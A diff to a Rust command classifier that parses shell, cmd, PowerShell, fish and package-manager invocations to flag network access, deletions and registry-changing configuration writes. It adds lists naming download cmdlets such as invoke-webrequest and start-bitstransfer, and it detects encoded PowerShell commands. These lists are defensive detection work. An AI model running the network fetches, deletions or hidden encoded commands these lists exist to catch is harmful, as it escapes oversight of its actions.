@@ -14,9 +14,11 @@
 //! What it understands, deliberately conservatively:
 //!
 //! - wrappers: `env`, `sudo`/`doas`/`su -c`, `nice`, `nohup`, `time`,
-//!   `timeout`, `command`, `exec`, `stdbuf`, `xargs`, `find -exec`;
+//!   `timeout`, `command`, `exec`, `stdbuf`, `xargs`, `find -exec`,
+//!   `corepack`;
 //! - shell strings: `sh|bash|zsh|… -c '<string>'` (and `-lc`, `-ec`, …),
-//!   `eval`, `trap`, a here-document or `stdin` given to a bare shell. The
+//!   `cmd /c`, `powershell -Command`, `fish --command`, `env -S`, `eval`,
+//!   `trap`, a here-document or `stdin` given to a bare shell. The
 //!   string is parsed (quotes, `;` `&&` `||` `|` `&`, subshells, `$(…)`,
 //!   backticks, here-documents, redirections, loops and `if`) and every
 //!   command in it is classified; what cannot be parsed or resolved
@@ -817,6 +819,12 @@ const NETWORK: &[&str] = &[
     "scoop",
     "open",
     "xdg-open",
+    "start",
+    "iwr",
+    "irm",
+    "invoke-webrequest",
+    "invoke-restmethod",
+    "start-bitstransfer",
     "mail",
     "sendmail",
     "mutt",
@@ -1248,13 +1256,93 @@ fn skip_options(args: &[String], value_opts: &[&str]) -> usize {
         if !a.starts_with('-') || a == "-" {
             return i;
         }
-        i += if value_opts.contains(&a.as_str()) {
-            2
-        } else {
-            1
-        };
+        i += if takes_next(a, value_opts) { 2 } else { 1 };
     }
     args.len()
+}
+
+/// Whether the option `a` takes the argument after it as its value: one of
+/// `value_opts`, an abbreviation of a long one, or a cluster that ends with a
+/// short one (`xargs -0n 1`); in `-n1` the value is attached.
+fn takes_next(a: &str, value_opts: &[&str]) -> bool {
+    if value_opts.contains(&a) {
+        return true;
+    }
+    if a.starts_with("--") {
+        return a.len() > 2 && value_opts.iter().any(|v| v.starts_with(a));
+    }
+    let short = |c: char| {
+        value_opts
+            .iter()
+            .any(|v| v.len() == 2 && v.ends_with(c) && !v.ends_with('-'))
+    };
+    a.char_indices()
+        .skip(1)
+        .find(|(_, c)| short(*c))
+        .is_some_and(|(k, c)| k + c.len_utf8() == a.len())
+}
+
+/// The lower-case name a program is looked up by: without its directory, a
+/// Windows launcher suffix (`npm.cmd`) and, for the interpreters and package
+/// managers installed under a versioned name (`pip3.12`), the version.
+fn program_name(first: &str) -> String {
+    let mut prog = basename(first).to_ascii_lowercase();
+    for suffix in [".exe", ".cmd", ".bat", ".ps1"] {
+        if let Some(p) = prog.strip_suffix(suffix) {
+            prog = p.to_owned();
+            break;
+        }
+    }
+    let base = prog.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.' || c == '-');
+    if matches!(
+        base,
+        "python"
+            | "pip"
+            | "node"
+            | "nodejs"
+            | "ruby"
+            | "gem"
+            | "bundle"
+            | "perl"
+            | "php"
+            | "lua"
+            | "composer"
+            | "go"
+            | "cargo"
+    ) {
+        prog.truncate(base.len());
+    }
+    prog
+}
+
+/// Indexes of the arguments that may be the sub-command: the first one that
+/// is neither an option nor the value of one in `value_opts`. After an option
+/// that is in neither list (and has no `=`), the next argument may be its
+/// value, so the one after it is a candidate too.
+fn sub_command_candidates(args: &[String], value_opts: &[&str], flags: &[&str]) -> Vec<usize> {
+    let mut found = vec![];
+    let mut may_be_a_value = false;
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i].as_str();
+        if a.starts_with('-') {
+            if value_opts.contains(&a) {
+                i += 2;
+                may_be_a_value = false;
+                continue;
+            }
+            may_be_a_value =
+                !(a == "--" || a.contains('=') || a.starts_with("--no-") || flags.contains(&a));
+        } else {
+            found.push(i);
+            if !may_be_a_value {
+                break;
+            }
+            may_be_a_value = false;
+        }
+        i += 1;
+    }
+    found
 }
 
 fn classify_cmd(argv: &[String], dyn_args: bool, stdin: Option<&str>, depth: usize, acc: &mut Acc) {
@@ -1267,33 +1355,14 @@ fn classify_cmd(argv: &[String], dyn_args: bool, stdin: Option<&str>, depth: usi
     };
     let rest = &argv[1..];
     let qualified = first.contains(['/', '\\']);
-    let mut prog = basename(first).to_ascii_lowercase();
-    if let Some(p) = prog.strip_suffix(".exe") {
-        prog = p.to_owned();
-    }
+    let prog = program_name(first);
     let prog = prog.as_str();
     scan_secret_paths(rest, acc);
 
     // Wrappers: classify what they run.
     match prog {
         "env" => {
-            // options, then NAME=VALUE assignments, then the command.
-            let mut i = skip_options(
-                rest,
-                &["-u", "-C", "--unset", "--chdir", "-S", "--split-string"],
-            );
-            while i < rest.len() && rest[i].contains('=') && !rest[i].starts_with('-') {
-                let name = rest[i].split('=').next().unwrap_or_default();
-                acc.taints_install = true;
-                if dangerous_env(name) {
-                    acc.raise(
-                        EffectClass::ProtectedWrite,
-                        format!("`{name}` changes what programs load or run"),
-                    );
-                }
-                i += 1;
-            }
-            classify_cmd(&rest[i.min(rest.len())..], dyn_args, stdin, depth + 1, acc);
+            classify_env(rest, dyn_args, stdin, depth, acc);
             return;
         }
         "sudo" | "doas" => {
@@ -1330,7 +1399,7 @@ fn classify_cmd(argv: &[String], dyn_args: bool, stdin: Option<&str>, depth: usi
             return;
         }
         "nice" | "ionice" | "nohup" | "setsid" | "caffeinate" | "stdbuf" | "unbuffer" | "time"
-        | "chronic" | "command" | "builtin" | "exec" | "arch"
+        | "chronic" | "command" | "builtin" | "exec" | "arch" | "call"
             if !rest.is_empty() =>
         {
             let value_opts: &[&str] = match prog {
@@ -1343,12 +1412,13 @@ fn classify_cmd(argv: &[String], dyn_args: bool, stdin: Option<&str>, depth: usi
                 "arch" => &["-arch"],
                 _ => &[],
             };
-            // `command -v x` / `command -V x` only look a name up.
-            if prog == "command" && rest.iter().any(|a| a == "-v" || a == "-V") {
-                return;
-            }
             if prog != "arch" || rest[0].starts_with('-') {
-                let i = skip_options(rest, value_opts);
+                let i = skip_options(rest, value_opts).min(rest.len());
+                // `command -v x` / `command -V x` only look a name up; the
+                // `-v` of `command curl -v` is curl's.
+                if prog == "command" && rest[..i].iter().any(|a| short_has(a, "vV")) {
+                    return;
+                }
                 classify_cmd(&rest[i.min(rest.len())..], dyn_args, stdin, depth + 1, acc);
                 return;
             }
@@ -1364,7 +1434,23 @@ fn classify_cmd(argv: &[String], dyn_args: bool, stdin: Option<&str>, depth: usi
             let i = skip_options(
                 rest,
                 &[
-                    "-I", "-J", "-L", "-l", "-n", "-P", "-s", "-d", "-E", "-a", "-R", "-S",
+                    "-I",
+                    "-J",
+                    "-L",
+                    "-n",
+                    "-P",
+                    "-s",
+                    "-d",
+                    "-E",
+                    "-a",
+                    "-R",
+                    "-S",
+                    "--arg-file",
+                    "--delimiter",
+                    "--max-args",
+                    "--max-procs",
+                    "--max-chars",
+                    "--process-slot-var",
                 ],
             );
             let inner = &rest[i.min(rest.len())..];
@@ -1389,6 +1475,48 @@ fn classify_cmd(argv: &[String], dyn_args: bool, stdin: Option<&str>, depth: usi
             }
             return;
         }
+        "cmd" => {
+            classify_windows_cmd(rest, stdin, depth, acc);
+            return;
+        }
+        "powershell" | "pwsh" => {
+            classify_powershell(rest, stdin, depth, acc);
+            return;
+        }
+        "corepack" => {
+            // `corepack npm ci`, `corepack yarn@4.1.0 add x` run that manager.
+            let manager = rest
+                .first()
+                .map(|a| a.split('@').next().unwrap_or_default().to_owned())
+                .filter(|m| {
+                    matches!(
+                        m.as_str(),
+                        "npm" | "npx" | "pnpm" | "pnpx" | "yarn" | "yarnpkg"
+                    )
+                });
+            if let Some(manager) = manager {
+                let mut inner = rest.to_vec();
+                inner[0] = if manager == "yarnpkg" {
+                    "yarn".into()
+                } else {
+                    manager
+                };
+                classify_cmd(&inner, dyn_args, stdin, depth + 1, acc);
+            } else if rest.iter().any(|a| {
+                matches!(
+                    a.as_str(),
+                    "prepare" | "install" | "use" | "up" | "pack" | "hydrate"
+                )
+            }) {
+                acc.raise(
+                    EffectClass::ExternalSideEffect,
+                    "`corepack` downloads a package manager",
+                );
+            } else {
+                acc.unknown("a `corepack` command");
+            }
+            return;
+        }
         "source" | "." => {
             // a script of the project: its writes are the barrier's business
             return;
@@ -1404,7 +1532,18 @@ fn classify_cmd(argv: &[String], dyn_args: bool, stdin: Option<&str>, depth: usi
         classify_git(rest, dyn_args, depth, acc);
         return;
     }
-    if matches!(prog, "rm" | "rmdir" | "unlink" | "trash" | "trash-put") {
+    if matches!(
+        prog,
+        "rm" | "rmdir"
+            | "unlink"
+            | "trash"
+            | "trash-put"
+            | "del"
+            | "erase"
+            | "rd"
+            | "remove-item"
+            | "ri"
+    ) {
         classify_rm(rest, dyn_args, acc);
         return;
     }
@@ -1567,57 +1706,295 @@ fn classify_find(args: &[String], depth: usize, acc: &mut Acc) {
     }
 }
 
-fn classify_shell(prog: &str, args: &[String], stdin: Option<&str>, depth: usize, acc: &mut Acc) {
-    // options with a separate value
-    let value_opts = ["-o", "+o", "-O", "+O", "--rcfile", "--init-file"];
+/// `env [options] [NAME=VALUE…] [command…]`. The value of `-S` is not data: it
+/// is split into words that take its place, the command included.
+fn classify_env(rest: &[String], dyn_args: bool, stdin: Option<&str>, depth: usize, acc: &mut Acc) {
+    const VALUE_OPTS: &[&str] = &["-u", "-C", "-P", "-a", "--unset", "--chdir", "--argv0"];
     let mut i = 0;
-    let mut inline = false;
-    while i < args.len() {
-        let a = &args[i];
+    while i < rest.len() {
+        let a = rest[i].as_str();
         if a == "--" {
             i += 1;
             break;
         }
-        if !a.starts_with('-') && !a.starts_with('+') {
+        if !a.starts_with('-') {
             break;
         }
-        if value_opts.contains(&a.as_str()) {
-            i += 2;
-            continue;
+        let split: Option<(&str, usize)> = if a.starts_with("--") {
+            let (name, value) = a.split_once('=').map_or((a, None), |(n, v)| (n, Some(v)));
+            "--split-string".starts_with(name).then(|| match value {
+                Some(v) => (v, i + 1),
+                None => (rest.get(i + 1).map_or("", String::as_str), i + 2),
+            })
+        } else {
+            // `-S`, `-iS`, `-Scurl …`, but not the `S` in `-uSHELL`.
+            a.char_indices()
+                .skip(1)
+                .find(|(_, c)| "uCPaS".contains(*c))
+                .filter(|(_, c)| *c == 'S')
+                .map(|(k, _)| match &a[k + 1..] {
+                    "" => (rest.get(i + 1).map_or("", String::as_str), i + 2),
+                    attached => (attached, i + 1),
+                })
+        };
+        if let Some((value, next)) = split {
+            // `\_` is a space there, and a line break separates words.
+            let mut script = format!("env {}", value.replace("\\_", " ").replace('\n', " "));
+            for word in &rest[next.min(rest.len())..] {
+                script.push_str(&format!(" '{}'", word.replace('\'', r"'\''")));
+            }
+            classify_string(&script, depth + 1, acc);
+            if let Some(fed) = stdin {
+                classify_string(fed, depth + 1, acc);
+            }
+            return;
         }
-        if a.starts_with('-') && !a.starts_with("--") && a[1..].contains('c') {
-            inline = true;
-            i += 1;
-            break;
+        i += if takes_next(a, VALUE_OPTS) { 2 } else { 1 };
+    }
+    while i < rest.len() && rest[i].contains('=') && !rest[i].starts_with('-') {
+        let name = rest[i].split('=').next().unwrap_or_default();
+        acc.taints_install = true;
+        if dangerous_env(name) {
+            acc.raise(
+                EffectClass::ProtectedWrite,
+                format!("`{name}` changes what programs load or run"),
+            );
         }
         i += 1;
     }
-    if inline {
-        // `bash -c <string> [name args…]`
-        match args.get(i) {
-            Some(s) => classify_string(s, depth + 1, acc),
-            None => acc.unknown("`-c` without a command string"),
+    classify_cmd(&rest[i.min(rest.len())..], dyn_args, stdin, depth + 1, acc);
+}
+
+/// `cmd /c <command line>`. Its quoting is not a POSIX shell's: `'` quotes
+/// nothing, `^` escapes and `\` separates directories.
+fn classify_windows_cmd(args: &[String], stdin: Option<&str>, depth: usize, acc: &mut Acc) {
+    let runs = args.iter().position(|a| {
+        let a = a.to_ascii_lowercase();
+        ["/c", "/k", "/r"].iter().any(|f| a.starts_with(f))
+    });
+    let script = match runs {
+        Some(i) => format!("{} {}", &args[i][2..], args[i + 1..].join(" ")),
+        None => match stdin {
+            Some(s) => s.to_owned(),
+            None => {
+                acc.unknown("an interactive shell whose commands are not known");
+                return;
+            }
+        },
+    };
+    let script = script.replace(['\'', '^'], "").replace('\\', "/");
+    for line in script.lines() {
+        classify_string(line.trim_start_matches([' ', '@']), depth + 1, acc);
+    }
+}
+
+/// `powershell -Command <script>`, whose options may be abbreviated and whose
+/// first operand is a command (a script file for `-File`).
+fn classify_powershell(args: &[String], stdin: Option<&str>, depth: usize, acc: &mut Acc) {
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i].to_ascii_lowercase().replace("--", "-");
+        let Some(name) = a.strip_prefix(['-', '/']).filter(|n| !n.is_empty()) else {
+            break;
+        };
+        if "command".starts_with(name) || name == "commandwithargs" || name == "cwa" {
+            i += 1;
+            break;
         }
-        return;
+        if "file".starts_with(name) {
+            // a script file of the project
+            return;
+        }
+        if name == "ec" || "encodedcommand".starts_with(name) {
+            acc.raise(
+                EffectClass::ExternalSideEffect,
+                "an encoded PowerShell command hides what it runs",
+            );
+            return;
+        }
+        let takes_none = ["no", "login", "mta", "sta", "interactive", "help", "?"];
+        i += if takes_none.iter().any(|f| name.starts_with(f)) {
+            1
+        } else {
+            2
+        };
     }
-    if prog == "busybox" && args.first().is_some_and(|a| !SHELLS.contains(&a.as_str())) {
-        classify_cmd(args, false, stdin, depth + 1, acc);
-        return;
+    let script = match args.get(i..).unwrap_or(&[]) {
+        [] => None,
+        [dash] if dash == "-" => None,
+        words => Some(words.join(" ")),
+    };
+    match script.as_deref().or(stdin) {
+        // A backtick escapes; it substitutes nothing.
+        Some(s) => {
+            let s = s.replace('`', "").replace('\\', "/");
+            classify_string(&s, depth + 1, acc);
+            scan_inline_code(&s, acc);
+        }
+        None => acc.unknown("an interactive shell whose commands are not known"),
     }
-    if args.get(i).is_some() {
+}
+
+/// `fish -c S`, `--command S`, `-C S` (run before the rest): each is a script.
+fn classify_fish(args: &[String], stdin: Option<&str>, depth: usize, acc: &mut Acc) {
+    let mut runs_only_the_command = false;
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i].as_str();
+        if a == "--" {
+            i += 1;
+            break;
+        }
+        if !a.starts_with('-') || a == "-" {
+            break;
+        }
+        // (the option, its attached value)
+        let (option, attached) = if a.starts_with("--") {
+            let (name, value) = a.split_once('=').map_or((a, None), |(n, v)| (n, Some(v)));
+            let option = if "--command".starts_with(name) {
+                Some('c')
+            } else if "--init-command".starts_with(name) {
+                Some('C')
+            } else if [
+                "--debug",
+                "--debug-output",
+                "--features",
+                "--profile",
+                "--profile-startup",
+            ]
+            .contains(&name)
+            {
+                Some('d')
+            } else {
+                None
+            };
+            (option, value)
+        } else {
+            match a
+                .char_indices()
+                .skip(1)
+                .find(|(_, c)| "cCdDfop".contains(*c))
+            {
+                Some((k, c)) => (Some(c), Some(&a[k + 1..]).filter(|v| !v.is_empty())),
+                None => (None, None),
+            }
+        };
+        i += 1;
+        let Some(option) = option else { continue };
+        let value = attached.or_else(|| {
+            i += 1;
+            args.get(i - 1).map(String::as_str)
+        });
+        if matches!(option, 'c' | 'C') {
+            runs_only_the_command |= option == 'c';
+            match value {
+                Some(script) => classify_string(script, depth + 1, acc),
+                None => acc.unknown("`-c` without a command string"),
+            }
+        }
+    }
+    if !runs_only_the_command {
+        classify_script_or_stdin(args.get(i), false, stdin, depth, acc);
+    }
+}
+
+/// A shell given a script file, or its commands on standard input.
+fn classify_script_or_stdin(
+    script: Option<&String>,
+    reads_stdin: bool,
+    stdin: Option<&str>,
+    depth: usize,
+    acc: &mut Acc,
+) {
+    let reads_stdin = reads_stdin
+        || script
+            .is_none_or(|s| matches!(s.as_str(), "/dev/stdin" | "/dev/fd/0" | "/proc/self/fd/0"));
+    if !reads_stdin {
         // a script file of the project
         return;
     }
-    // no script: it reads commands from standard input
     match stdin {
         Some(s) => classify_string(s, depth + 1, acc),
         None => acc.unknown("an interactive shell whose commands are not known"),
     }
 }
 
+fn classify_shell(prog: &str, args: &[String], stdin: Option<&str>, depth: usize, acc: &mut Acc) {
+    if prog == "busybox" {
+        // `busybox sh -c S`, `busybox wget …`: the applet is the program.
+        if args.is_empty() {
+            acc.unknown("`busybox` without an applet");
+        } else {
+            classify_cmd(args, false, stdin, depth + 1, acc);
+        }
+        return;
+    }
+    if prog == "fish" {
+        classify_fish(args, stdin, depth, acc);
+        return;
+    }
+    // Where the option letter `o` finds its option's name: zsh and the Korn
+    // shells take the rest of the cluster if there is one (`-oerrexit`), the
+    // others always one of the arguments after the cluster.
+    let attached_names = matches!(prog, "zsh" | "ksh" | "mksh");
+    let mut inline = false;
+    let mut reads_stdin = false;
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i].as_str();
+        i += 1;
+        if a == "--" || a == "-" {
+            break;
+        }
+        if !a.starts_with(['-', '+']) {
+            i -= 1;
+            break;
+        }
+        if a.starts_with("--") {
+            if matches!(a, "--rcfile" | "--init-file" | "--emulate") {
+                i += 1;
+            }
+            continue;
+        }
+        for (k, c) in a.char_indices().skip(1) {
+            match c {
+                'c' => inline = true,
+                's' => reads_stdin = true,
+                'o' | 'O' if attached_names && k + 1 < a.len() => break,
+                'o' | 'O' => i += 1,
+                _ => {}
+            }
+        }
+    }
+    if inline {
+        // `bash -c [more options] <string> [name args…]`
+        match args.get(i) {
+            Some(s) => classify_string(s, depth + 1, acc),
+            None => acc.unknown("`-c` without a command string"),
+        }
+        return;
+    }
+    classify_script_or_stdin(args.get(i), reads_stdin, stdin, depth, acc);
+}
+
+/// `python -m <module> args…`.
+fn classify_python_module(module: &str, args: &[String], acc: &mut Acc) {
+    match module {
+        "ensurepip" => acc.raise(
+            EffectClass::ExternalSideEffect,
+            "`python -m ensurepip` installs packages",
+        ),
+        "http.server" | "smtpd" | "aiosmtpd" | "xmlrpc.server" | "ftplib" => acc.raise(
+            EffectClass::ExternalSideEffect,
+            format!("`python -m {module}` opens a network service"),
+        ),
+        _ if BUILD.contains(&module) => classify_build(module, args, acc),
+        _ => {}
+    }
+}
+
 fn classify_interpreter(prog: &str, args: &[String], acc: &mut Acc) {
     let (inline_flags, value_flags): (&[&str], &[&str]) = match prog {
-        "python" | "python3" | "py" => (&["-c"], &["-W", "-X", "-Q"]),
         "node" | "nodejs" => (
             &["-e", "--eval", "-p", "--print"],
             &[
@@ -1639,7 +2016,8 @@ fn classify_interpreter(prog: &str, args: &[String], acc: &mut Acc) {
         "elixir" => (&["-e"], &["-r", "-pr", "-pa"]),
         _ => (&[], &[]),
     };
-    if args.iter().any(|a| {
+    // Only as the first argument: later it may be the script's own.
+    if args.first().is_some_and(|a| {
         matches!(
             a.as_str(),
             "--version" | "-V" | "-version" | "--help" | "-h"
@@ -1647,9 +2025,39 @@ fn classify_interpreter(prog: &str, args: &[String], acc: &mut Acc) {
     }) {
         return;
     }
+    let is_python = matches!(prog, "python" | "python3" | "py");
     let mut i = 0;
-    while i < args.len() {
+    'args: while i < args.len() {
         let a = &args[i];
+        if is_python && a.len() > 1 && a.starts_with('-') && !a.starts_with("--") {
+            // Python reads a cluster letter by letter, and `c`, `m`, `W` and
+            // `X` take what is left of it or the next argument: `-mpip`,
+            // `-Im pip`, `-Bc code`.
+            for (k, c) in a.char_indices().skip(1) {
+                if !"cmWXQ".contains(c) {
+                    continue;
+                }
+                let attached = Some(&a[k + 1..]).filter(|v| !v.is_empty());
+                let next = i + 1 + usize::from(attached.is_none());
+                let value = attached.or_else(|| args.get(i + 1).map(String::as_str));
+                match (c, value) {
+                    ('c', Some(code)) => scan_inline_code(code, acc),
+                    ('c', None) => acc.unknown("inline code flag without code"),
+                    ('m', _) => classify_python_module(
+                        value.unwrap_or_default(),
+                        args.get(next..).unwrap_or(&[]),
+                        acc,
+                    ),
+                    _ => {
+                        i = next;
+                        continue 'args;
+                    }
+                }
+                return;
+            }
+            i += 1;
+            continue;
+        }
         if inline_flags.contains(&a.as_str()) {
             match args.get(i + 1) {
                 Some(code) => scan_inline_code(code, acc),
@@ -1676,39 +2084,9 @@ fn classify_interpreter(prog: &str, args: &[String], acc: &mut Acc) {
                 return;
             }
         }
-        if prog.starts_with("python") || prog == "py" {
-            if a == "-m" {
-                let module = args.get(i + 1).map_or("", String::as_str);
-                match module {
-                    "pip" | "pipx" | "ensurepip" | "venv" => {
-                        let verbs = network_verbs("pip").unwrap_or(&[]);
-                        if module == "ensurepip"
-                            || args
-                                .get(i + 2..)
-                                .unwrap_or(&[])
-                                .iter()
-                                .any(|t| verbs.contains(&t.as_str()))
-                        {
-                            acc.raise(
-                                EffectClass::ExternalSideEffect,
-                                format!("`python -m {module}` installs packages from the network"),
-                            );
-                        }
-                    }
-                    "http.server" | "smtpd" | "aiosmtpd" | "xmlrpc.server" | "ftplib" => {
-                        acc.raise(
-                            EffectClass::ExternalSideEffect,
-                            format!("`python -m {module}` opens a network service"),
-                        );
-                    }
-                    _ => {}
-                }
-                return;
-            }
-            if a == "-" {
-                acc.unknown("code read from standard input");
-                return;
-            }
+        if is_python && a == "-" {
+            acc.unknown("code read from standard input");
+            return;
         }
         if a.starts_with('-') {
             i += if value_flags.contains(&a.as_str()) {
@@ -1805,8 +2183,174 @@ fn scan_inline_code(code: &str, acc: &mut Acc) {
     }
 }
 
+/// The sub-commands of a Node package manager that reach the network and that
+/// [`network_verbs`] does not name, judged by the sub-command's own position (a
+/// script may be called `fetch`). npm runs nothing but its own commands and
+/// takes any abbreviation of them, so there everything but a local command,
+/// spelled exactly, counts; the others run a project's script by its name.
+fn node_sub_command_reaches(prog: &str, args: &[String]) -> Option<String> {
+    let (value_opts, flags): (&[&str], &[&str]) = match prog {
+        "npm" => (
+            &[
+                "--prefix",
+                "-C",
+                "-w",
+                "--workspace",
+                "--loglevel",
+                "--omit",
+                "--include",
+            ],
+            &[
+                "-s",
+                "--silent",
+                "-q",
+                "--quiet",
+                "-d",
+                "-dd",
+                "-ddd",
+                "--verbose",
+                "-ws",
+                "--workspaces",
+                "--include-workspace-root",
+                "--if-present",
+                "--ignore-scripts",
+                "--foreground-scripts",
+                "--offline",
+                "--prefer-offline",
+                "--json",
+                "--yes",
+                "-y",
+                "--global",
+                "-g",
+                "--version",
+                "-v",
+                "--help",
+                "-h",
+            ],
+        ),
+        "pnpm" => (
+            &["-C", "--dir", "-F", "--filter", "--filter-prod"],
+            &["-r", "--recursive", "-w", "-s", "--silent", "--parallel"],
+        ),
+        "yarn" => (&["--cwd"], &["-s", "--silent"]),
+        "bun" => (&["--cwd", "-c", "--config", "-r", "--env-file"], &["-b"]),
+        _ => return None,
+    };
+    let reaches = |i: usize| {
+        let after: Vec<&str> = args[i + 1..]
+            .iter()
+            .map(String::as_str)
+            .filter(|a| !a.starts_with('-'))
+            .collect();
+        let sub = args[i].as_str();
+        match prog {
+            "npm" => match sub {
+                "run" | "run-script" | "rum" | "urn" | "test" | "tst" | "t" | "start" | "stop"
+                | "restart" | "ls" | "list" | "ll" | "la" | "explain" | "why" | "query" | "pkg"
+                | "version" | "verison" | "help" | "hlep" | "help-search" | "root" | "prefix"
+                | "bin" | "completion" | "config" | "c" | "get" | "set" | "rebuild" | "rb"
+                | "prune" | "shrinkwrap" | "sbom" => false,
+                "cache" => after.first() == Some(&"add"),
+                // A package of the registry, not the project.
+                "pack" => after.iter().any(|a| !a.starts_with('.')),
+                _ => true,
+            },
+            "pnpm" => {
+                matches!(
+                    sub,
+                    "fetch" | "it" | "install-test" | "ic" | "install-clean" | "uni" | "unlink"
+                        | "dislink" | "patch-remove" | "with" | "runtime" | "rt" | "deploy"
+                        | "stage" | "undeprecate" | "dist-tags" | "owners" | "s" | "se" | "find"
+                        | "show" | "v" | "stars" | "whoami" | "bugs" | "docs" | "home" | "repo"
+                )
+                // A word that is neither a command nor a script is a program.
+                || (NETWORK.contains(&sub) && sub != "start")
+            }
+            "yarn" => {
+                matches!(
+                    sub,
+                    "set" | "policies" | "npm" | "global" | "tag" | "plugin"
+                ) || (sub == "workspaces" && after.contains(&"focus"))
+            }
+            _ => matches!(sub, "a" | "c"),
+        }
+    };
+    // `pnpm recursive fetch` is `pnpm -r fetch`.
+    let skipped = usize::from(
+        prog == "pnpm"
+            && args
+                .first()
+                .is_some_and(|a| matches!(a.as_str(), "recursive" | "multi" | "m")),
+    );
+    sub_command_candidates(&args[skipped..], value_opts, flags)
+        .into_iter()
+        .map(|i| i + skipped)
+        .find(|i| reaches(*i))
+        .map(|i| args[i].clone())
+}
+
+/// Whether the command writes the package manager's own configuration, which
+/// names the registries, proxies and programs of every later command, for most
+/// of them in the person's home directory.
+fn writes_tool_config(prog: &str, args: &[String]) -> bool {
+    let words: Vec<&str> = args
+        .iter()
+        .map(String::as_str)
+        .filter(|a| !a.starts_with('-'))
+        .collect();
+    let flag = |names: &[&str]| args.iter().any(|a| names.contains(&a.as_str()));
+    let after = |sub: &[&str]| {
+        words
+            .iter()
+            .position(|w| sub.contains(w))
+            .map(|i| &words[i + 1..])
+    };
+    let sets = |after: Option<&[&str]>| {
+        after.is_some_and(|w| {
+            w.iter()
+                .any(|a| matches!(*a, "set" | "delete" | "rm" | "unset" | "edit" | "fix"))
+        })
+    };
+    let runs_a_script = matches!(
+        words.first(),
+        Some(&("run" | "run-script" | "test" | "exec" | "x"))
+    );
+    match prog {
+        "npm" | "pnpm" | "yarn" if runs_a_script => false,
+        "npm" | "pnpm" => words.first() == Some(&"set") || sets(after(&["config", "c"])),
+        "yarn" | "pip" | "pip3" => sets(after(&["config"])),
+        "go" => {
+            after(&["env"]).is_some()
+                && args
+                    .iter()
+                    .any(|a| matches!(a.trim_start_matches('-'), "w" | "u" | "w=true" | "u=true"))
+        }
+        // `config KEY` reads, `config KEY VALUE` writes.
+        "bundle" | "composer" | "poetry" => {
+            words.first() == Some(&"config")
+                && !matches!(words.get(1), Some(&("get" | "list")))
+                && (words.len() > 2 || flag(&["--unset", "--delete", "-e", "--editor"]))
+        }
+        "gem" => {
+            words.first() == Some(&"sources")
+                && args
+                    .iter()
+                    .any(|a| a.starts_with('-') && !matches!(a.as_str(), "-l" | "--list"))
+        }
+        _ => false,
+    }
+}
+
 fn classify_build(prog: &str, args: &[String], acc: &mut Acc) {
     let head = before_dashdash(args);
+    if writes_tool_config(prog, args) {
+        acc.protected_path = true;
+        acc.taints_install = true;
+        acc.raise(
+            EffectClass::ProtectedWrite,
+            format!("`{prog}` writes its configuration, which can name another registry"),
+        );
+    }
     // Tools whose first word is the sub-command (`cargo +nightly test`,
     // `dotnet add package`): only that word names the verb, so a test
     // filter called `login` is not `cargo login`.
@@ -1862,12 +2406,46 @@ fn classify_build(prog: &str, args: &[String], acc: &mut Acc) {
                 hit = words.iter().copied().find(|w| verbs.contains(w));
             }
         }
-        // npm's other names for its install commands, and their abbreviations.
-        if hit.is_none() && prog == "npm" {
-            hit = words.first().copied().filter(|w| {
-                ["ins", "isn", "cle"].iter().any(|p| w.starts_with(p))
-                    || matches!(*w, "it" | "ic" | "cit" | "sit" | "ad" | "cl")
-            });
+        // `go run pkg@version` fetches a module the project does not name.
+        if hit.is_none()
+            && prog == "go"
+            && let Some(("run", after)) = words.split_first().map(|(f, r)| (*f, r))
+            && after
+                .iter()
+                .take_while(|w| !w.starts_with(['.', '/']) && !w.ends_with(".go"))
+                .any(|w| w.contains('@'))
+        {
+            hit = Some("run");
+        }
+        // Composer, RubyGems and Bundler take any unambiguous abbreviation of
+        // a sub-command, and `bundle` alone installs.
+        if hit.is_none() && matches!(prog, "gem" | "bundle" | "composer") {
+            let more: &[&str] = match prog {
+                "composer" => &[
+                    "reinstall",
+                    "self-update",
+                    "selfupdate",
+                    "search",
+                    "audit",
+                    "archive",
+                ],
+                "gem" => &["search", "exec", "mirror"],
+                _ => &[],
+            };
+            let value_opts = &["-d", "--working-dir", "-C", "--config-file", "--gemfile"];
+            hit = sub_command_candidates(args, value_opts, &["-q", "-n", "-v", "-vv", "-vvv"])
+                .into_iter()
+                .map(|i| args[i].as_str())
+                .find(|w| verbs.iter().chain(more).any(|v| v.starts_with(w)));
+            let asks_about_itself = head
+                .iter()
+                .any(|a| matches!(a.as_str(), "-v" | "--version" | "-h" | "--help"));
+            if prog == "bundle"
+                && !asks_about_itself
+                && head.first().is_none_or(|a| a.starts_with('-'))
+            {
+                hit = hit.or(Some("(install)"));
+            }
         }
         // `pnpm exec`/`yarn exec`/`bun x` run a local binary: classify it.
         if matches!(prog, "pnpm" | "yarn" | "bun")
@@ -1882,7 +2460,10 @@ fn classify_build(prog: &str, args: &[String], acc: &mut Acc) {
         if hit.is_none() && prog == "yarn" && head.iter().all(|a| a.starts_with('-')) {
             hit = Some("(install)");
         }
-        if let Some(h) = hit {
+        let reaches = hit
+            .map(str::to_owned)
+            .or_else(|| node_sub_command_reaches(prog, args));
+        if let Some(h) = reaches {
             let why = format!("`{prog} {h}` fetches, installs or publishes through the network");
             if is_dependency_install(prog, args) {
                 acc.raise_dependency_install(why);
@@ -1951,7 +2532,22 @@ fn is_dependency_install(prog: &str, args: &[String]) -> bool {
                 "--legacy-peer-deps",
                 "--omit=dev",
                 "--omit=optional",
+                "--omit=peer",
                 "--include=dev",
+                "--include=optional",
+                "--include=peer",
+                "--only=production",
+                "--only=prod",
+                "--no-optional",
+                "--no-save",
+                "--no-package-lock",
+                "--package-lock-only",
+                "--strict-peer-deps",
+                "--foreground-scripts",
+                "--audit=false",
+                "--fund=false",
+                "--progress=false",
+                "--loglevel=error",
                 "--production",
                 "--silent",
                 "-s",
@@ -1969,7 +2565,14 @@ fn is_dependency_install(prog: &str, args: &[String]) -> bool {
                 "--prefer-offline",
                 "--offline",
                 "--prod",
+                "-P",
+                "--dev",
+                "-D",
                 "--no-optional",
+                "--recursive",
+                "-r",
+                "--lockfile-only",
+                "--reporter=append-only",
                 "--silent",
                 "-s",
             ],
@@ -1978,6 +2581,11 @@ fn is_dependency_install(prog: &str, args: &[String]) -> bool {
             &[&[], &["install"]],
             &[
